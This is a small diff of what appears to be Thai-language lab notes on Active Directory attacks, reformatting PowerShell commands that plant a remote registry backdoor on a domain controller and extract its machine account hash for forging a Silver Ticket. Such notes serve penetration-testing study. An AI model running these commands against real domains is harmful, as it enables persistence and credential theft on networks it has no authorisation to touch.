@@ -47,8 +47,7 @@ Invoke-Command -ScriptBlock {whoami} `
 
 ```powershell
 # ติดตั้ง
-Add-RemoteRegBackdoor -ComputerName dcorp-dc `
--Trustee student1 -Verbose
+Add-RemoteRegBackdoor -ComputerName dcorp-dc -Trustee student1 -Verbose
 
 # ดึง Machine Account Hash → เอาไปทำ Silver Ticket
 Get-RemoteMachineAccountHash -ComputerName dcorp-dc -Verbose
